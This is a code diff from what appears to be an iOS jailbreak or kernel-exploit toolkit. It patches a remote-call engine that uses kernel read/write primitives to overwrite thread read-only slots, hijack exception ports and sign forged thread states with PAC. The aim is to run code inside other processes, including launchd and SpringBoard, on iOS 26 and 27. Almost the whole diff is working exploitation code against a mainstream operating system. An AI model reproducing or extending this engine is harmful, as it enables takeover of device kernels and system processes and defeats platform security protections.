@@ -967,6 +967,12 @@ bool remote_call_duo_session_lost(bool *restarted) {
 bool remote_call_run_main_loop(unsigned milliseconds) {
     if (!remote_call_duo_session_active()) return false;
     NSError *error = nil;
+    if (terminus_backend_is_helper_client()) {
+        if (terminus_backend_helper_duo_run_loop(milliseconds, &error)) return true;
+        printf("[DUO] helper run loop for %u ms failed: %s\n", milliseconds,
+               error.localizedDescription.UTF8String ?: "unknown");
+        return false;
+    }
     if (krw_duo_general_run_loop(milliseconds, &error)) return true;
     printf("[DUO] run loop for %u ms failed: %s\n", milliseconds,
            error.localizedDescription.UTF8String ?: "unknown");
@@ -2210,23 +2216,26 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
                 continue;
             }
             if (terminus_backend_is_active()) {
-                // Terminus/H12: the helper's saved TRO slot must go through
-                // the max carrier (or the exact store when the target TRO is
-                // lower), matching the demo's rc_patch_slot.
-                int canary = terminus_backend_kmax64(
-                    slot, g_RC_dummyThreadTro - 1);
-                if (canary != 0) {
-                    printf("[RC] iOS 27: tro-slot canary failed slot=%#llx r=%d\n",
-                           slot, canary);
-                    break;
-                }
+                // Socket carrier writes the target TRO directly without the ANE
+                // max-carrier canary; H12/H18 ANE carriers use the max canary.
                 int wr = 0;
-                if (ios27TargetTro > g_RC_dummyThreadTro) {
-                    wr = terminus_backend_kmax64(slot, ios27TargetTro);
-                } else {
+                if (terminus_backend_uses_socket_carrier()) {
                     wr = terminus_backend_kwrite64_exact(slot, ios27TargetTro);
-                    if (wr != 0) {
-                        terminus_backend_kmax64(slot, g_RC_dummyThreadTro);
+                } else {
+                    int canary = terminus_backend_kmax64(
+                        slot, g_RC_dummyThreadTro - 1);
+                    if (canary != 0) {
+                        printf("[RC] iOS 27: tro-slot canary failed slot=%#llx r=%d\n",
+                               slot, canary);
+                        break;
+                    }
+                    if (ios27TargetTro > g_RC_dummyThreadTro) {
+                        wr = terminus_backend_kmax64(slot, ios27TargetTro);
+                    } else {
+                        wr = terminus_backend_kwrite64_exact(slot, ios27TargetTro);
+                        if (wr != 0) {
+                            terminus_backend_kmax64(slot, g_RC_dummyThreadTro);
+                        }
                     }
                 }
                 if (wr != 0) {
@@ -2273,21 +2282,28 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
         memset(dataBuff, 0, 0x1000);
         kreadbuf(pageBase, &dataBuff, 0x1000);
 
+        uint64_t scanBase = pageBase;
         uint64_t needleVal = g_RC_dummyThreadTro;
         void *match = memmem(dataBuff, 0x1000, &needleVal, sizeof(needleVal));
+        if (!match && terminus_backend_is_active()) {
+            memset(dataBuff, 0, 0x1000);
+            kreadbuf(kernelSP, &dataBuff, 0x400);
+            match = memmem(dataBuff, 0x400, &needleVal, sizeof(needleVal));
+            if (match) scanBase = kernelSP;
+        }
         if (!match) {
             if (logMiss) printf("[%s:%d] Couldn't find g_RC_dummyThreadTro\n", __FUNCTION__, __LINE__);
             continue;
         }
         size_t foundOffset = (size_t)((uint8_t *)match - (uint8_t *)dataBuff);
-        uint64_t found = (uint64_t)foundOffset + 0x3000;
         memset(dataBuff, 0, 0x1000);
 
         bool correctTro = false;
-        uint64_t checkAddr = trunc_page(kernelSP) + found + 0x18ULL;
+        uint64_t slot = scanBase + (uint64_t)foundOffset;
+        uint64_t checkAddr = slot + 0x18ULL;
         uint64_t checkVal  = kread64(checkAddr);
 
-        uint64_t checkAddr2 = trunc_page(kernelSP) + found + 0x10ULL;   // on iPad 7(arm64)/18.3.2, offsets may be different
+        uint64_t checkAddr2 = slot + 0x10ULL;   // on iPad 7(arm64)/18.3.2, offsets may be different
         uint64_t checkVal2  = kread64(checkAddr2);
 
         if (checkVal == exceptionMask || checkVal2 == exceptionMask) {
@@ -2301,7 +2317,7 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
             continue;
         }
 
-        if (found && correctTro) {
+        if (slot && correctTro) {
             if (thread_get_task(currThread) == g_RC_taskAddr) {
                 uint64_t tro = thread_get_t_tro(currThread);
                 if (!is_kaddr_valid(tro)) {
@@ -2309,26 +2325,28 @@ static bool set_exception_port_on_thread_gated(mach_port_t exceptionPort, uint64
                            __FUNCTION__, __LINE__, tro);
                     continue;
                 }
-                uint64_t slot = trunc_page(kernelSP) + found;
                 if (terminus_backend_is_active()) {
-                    // Terminus/H12: the helper's saved TRO slot must go
-                    // through the max carrier (or the exact store when the
-                    // target TRO is lower), matching the demo's rc_patch_slot.
-                    int canary = terminus_backend_kmax64(
-                        slot, g_RC_dummyThreadTro - 1);
-                    if (canary != 0) {
-                        printf("[RC] iOS 27: tro-slot canary failed "
-                               "slot=%#llx r=%d\n", slot, canary);
-                        break;
-                    }
+                    // Socket carrier writes the target TRO directly without the
+                    // ANE max-carrier canary; H12/H18 ANE carriers use max canary.
                     int wr = 0;
-                    if (tro > g_RC_dummyThreadTro) {
-                        wr = terminus_backend_kmax64(slot, tro);
-                    } else {
+                    if (terminus_backend_uses_socket_carrier()) {
                         wr = terminus_backend_kwrite64_exact(slot, tro);
-                        if (wr != 0) {
-                            terminus_backend_kmax64(slot,
-                                                    g_RC_dummyThreadTro);
+                    } else {
+                        int canary = terminus_backend_kmax64(
+                            slot, g_RC_dummyThreadTro - 1);
+                        if (canary != 0) {
+                            printf("[RC] iOS 27: tro-slot canary failed "
+                                   "slot=%#llx r=%d\n", slot, canary);
+                            break;
+                        }
+                        if (tro > g_RC_dummyThreadTro) {
+                            wr = terminus_backend_kmax64(slot, tro);
+                        } else {
+                            wr = terminus_backend_kwrite64_exact(slot, tro);
+                            if (wr != 0) {
+                                terminus_backend_kmax64(slot,
+                                                        g_RC_dummyThreadTro);
+                            }
                         }
                     }
                     if (wr != 0) {
@@ -2482,8 +2500,8 @@ bool sign_state(uint64_t signingThread, arm_thread_state64_internal *state, uint
     if (off_thread_machine_flags && signingThread) {
         uint32_t jopFlags = kread32(signingThread + off_thread_machine_flags);
         if (jopFlags & 1u) {
-            if (pc) state->__pc = pc;
-            if (lr) state->__lr = lr;
+            if (pc) state->__pc = native_strip(pc);
+            if (lr) state->__lr = native_strip(lr);
             state->__flags = 0;
             return true;
         }
@@ -2615,7 +2633,9 @@ static void rc_reply_crash_repark(ExceptionMessage *e, uint64_t parkPC,
     // gate refuses the sign we reply the unmodified state below, which still
     // re-traps to our port.
     arm_thread_state64_internal st = e->threadState;
-    if (sign_state(g_RC_trojanThreadAddr, &st, parkPC, parkLR)) {
+    uint64_t signingThread = (parkPC == FAKE_PC_TROJAN && g_RC_callThreadAddr)
+        ? g_RC_callThreadAddr : g_RC_trojanThreadAddr;
+    if (sign_state(signingThread, &st, parkPC, parkLR)) {
         rc_reply_with_state(e, &st);
     } else {
         printf("[RC] re-park sign failed (KRW lost?) — replying unmodified; "
@@ -2865,7 +2885,7 @@ uint64_t do_remote_call_stable(int timeout, const char *name,
         return res;
     }
 
-    uint64_t pcAddr = (uint64_t)dlsym(RTLD_DEFAULT, name);
+    uint64_t pcAddr = native_strip((uint64_t)dlsym(RTLD_DEFAULT, name));
     if (!pcAddr) {
         printf("[%s:%d] Unable to find symbol: %s\n", __FUNCTION__, __LINE__, name);
         g_RC_success = false;
@@ -2999,7 +3019,8 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
     exc.threadState.__x[5] = x5;
     exc.threadState.__x[6] = x6;
     exc.threadState.__x[7] = x7;
-    if (!sign_state(g_RC_trojanThreadAddr, &exc.threadState, pcAddr, FAKE_LR_TROJAN)) {
+    uint64_t signingThread = g_RC_callThreadAddr ?: g_RC_trojanThreadAddr;
+    if (!sign_state(signingThread, &exc.threadState, pcAddr, FAKE_LR_TROJAN)) {
         // KRW died mid-call before the PAC sign — this is exactly the 17:50:30
         // case (live 10.log): a background detach slipped in and the thread was
         // dispatched with PC=-1, killing launchd 25 s later. NEVER dispatch on
@@ -3381,14 +3402,15 @@ static int rc_drain_stray_traps(mach_port_t port, const char *tag, int *outParke
                 continue;
             }
             if (port == g_RC_secondExceptionPort && !exitedSynthetic) {
-                uint64_t exitAddr = (uint64_t)dlsym(RTLD_DEFAULT, "pthread_exit");
+                uint64_t exitAddr = native_strip((uint64_t)dlsym(RTLD_DEFAULT, "pthread_exit"));
                 arm_thread_state64_internal st = stray.threadState;
                 st.__x[0] = 0;
                 // Round 22: LR = signed pthread_exit too — a pthread_exit that
                 // RETURNS must re-enter itself, never branch to the 0x401
                 // sentinel on a port that is seconds from destruction.
-                if (exitAddr && g_RC_trojanThreadAddr &&
-                    sign_state(g_RC_trojanThreadAddr, &st, exitAddr, exitAddr)) {
+                uint64_t exitSigningThread = g_RC_callThreadAddr ?: g_RC_trojanThreadAddr;
+                if (exitAddr && exitSigningThread &&
+                    sign_state(exitSigningThread, &st, exitAddr, exitAddr)) {
                     rc_reply_with_state(&stray, &st);
                     exitedSynthetic = true;
                     n++;
@@ -3791,7 +3813,8 @@ static bool rc_dispatch_exit_once(uint64_t funcAddr, int waitMS, const char *wha
     }
     arm_thread_state64_internal st = exc.threadState;
     st.__x[0] = 0;
-    if (!sign_state(g_RC_trojanThreadAddr, &st, funcAddr, funcAddr)) {
+    uint64_t exitSigningThread = g_RC_callThreadAddr ?: g_RC_trojanThreadAddr;
+    if (!sign_state(exitSigningThread, &st, funcAddr, funcAddr)) {
         // Cannot sign (KRW lost) — re-park unharmed rather than dispatch a
         // garbage PC (the 17:50:30 class).
         rc_reply_with_state(&exc, &exc.threadState);
@@ -3818,8 +3841,8 @@ static bool rc_exit_synthetic_confirmed(const char *where)
     if (!g_RC_callThreadAddr)
         return true;
 
-    uint64_t exitAddr  = (uint64_t)dlsym(RTLD_DEFAULT, "pthread_exit");
-    uint64_t pauseAddr = (uint64_t)dlsym(RTLD_DEFAULT, "pause");
+    uint64_t exitAddr  = native_strip((uint64_t)dlsym(RTLD_DEFAULT, "pthread_exit"));
+    uint64_t pauseAddr = native_strip((uint64_t)dlsym(RTLD_DEFAULT, "pause"));
 
     // F-09: rc_synthetic_thread_gone() is true only for a VERIFIED death; an
     // unverifiable state (KRW down / read failed) counts as still parked, so
@@ -5292,8 +5315,12 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         return -1;
     }
     // The engine below was written for iOS 26 and older. On Terminus devices
-    // other processes are reached with a named Duo session, or not at all.
+    // other processes are reached with a named Duo session, except launchd
+    // when the target supports launchd-backed TerminusHelper spawning.
+    BOOL allowLaunchd = (process && strcmp(process, "launchd") == 0 &&
+                         terminus_backend_launchd_remote_call_supported());
     if (terminus_backend_target_supported() &&
+        !allowLaunchd &&
         (!process || strcmp(process, "SpringBoard") != 0)) {
         printf("[RC] %s can't be reached this way on iOS 27\n", process ?: "?");
         log_user("[RC] Connecting to %s isn't available on iOS 27 yet. Nothing was changed.\n",
